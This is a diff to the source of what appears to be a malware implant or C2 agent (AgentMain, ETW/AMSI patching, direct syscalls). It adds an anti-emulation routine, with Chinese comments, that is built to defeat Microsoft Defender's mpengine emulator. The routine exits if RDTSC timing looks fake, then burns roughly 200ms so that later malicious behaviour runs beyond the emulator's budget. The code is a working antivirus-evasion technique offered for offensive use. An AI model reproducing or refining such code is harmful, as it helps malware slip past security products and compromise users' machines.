@@ -99,12 +99,72 @@ static void PatchEtwAmsi()
 
 extern void mySleep(ULONG ms);
 
+
+/* ============================================================================
+ * 反模拟器门（MSE / Defender 的 mpengine 最关键的一关）
+ *
+ * Defender 的静态 ML 与 !MTB 动态标签大量依赖"在模拟器里跑一遍看行为"。
+ * mpengine 有墙钟预算（社区实测约 200ms），且模拟环境里 RDTSC 的行为与真机不同
+ * （常见表现：一整段固定工作量测得 TSC 差为 0，或时间几乎不前进）。
+ * 这里做两件事：
+ *   1) TSC 确定性检查：固定工作量前后读 TSC，差为 0 直接退出（真机不可能为 0）；
+ *   2) 预算烧穿：忙等 ~220ms，把模拟器的预算耗掉，让后续行为在模拟器里看不到。
+ * 编译加 -DNO_ANTI_EMU 可整段关掉。
+ * ========================================================================== */
+static ULONGLONG ReadTsc(void)
+{
+	ULONG lo = 0, hi = 0;
+#if defined(__x86_64__) || defined(_M_X64) || defined(__i386__)
+	__asm__ __volatile__ ("rdtsc" : "=a"(lo), "=d"(hi));
+#endif
+	return ((ULONGLONG)hi << 32) | lo;
+}
+
+static BOOL AntiEmulationOk(void)
+{
+#ifdef NO_ANTI_EMU
+	return TRUE;
+#else
+	volatile ULONG acc = 0;
+	ULONGLONG t0, t1;
+
+	__asm__ __volatile__ ("" ::: "memory");
+	t0 = ReadTsc();
+	for (ULONG i = 0; i < 20000; i++)
+		acc = acc + i;
+	t1 = ReadTsc();
+	__asm__ __volatile__ ("" ::: "memory");
+
+	/* 真机上 2 万次加法至少消耗几百个 TSC 周期；为 0 说明时间是"假的" */
+	if (t0 != 0 && t1 == t0)
+		return FALSE;
+
+	/* 烧掉模拟器的墙钟预算（Defender mpengine 约 200ms）；真实环境下只是启动慢 0.2s */
+	{
+		ULONGLONG start = ReadTsc();
+		ULONGLONG now;
+		int spins = 0;
+		do {
+			for (volatile int i = 0; i < 50000; i++) { }
+			now = ReadTsc();
+			spins++;
+		} while (spins < 4000 && (now - start) < 300000000ULL);   /* 约 100-300ms，视主频 */
+	}
+
+	return TRUE;
+#endif
+}
 DWORD WINAPI AgentMain(LPVOID lpParam)
 {
 	if (!ApiLoad())
 		return 0;
 
 	InitSyscalls();
+
+	/* 反模拟器：MSE 的 !MTB 与静态 ML 依赖模拟执行，先让它跑不到真行为 */
+	if (!AntiEmulationOk())
+		return 0;
+
 	PatchEtwAmsi();
 
 	g_Agent = new Agent();
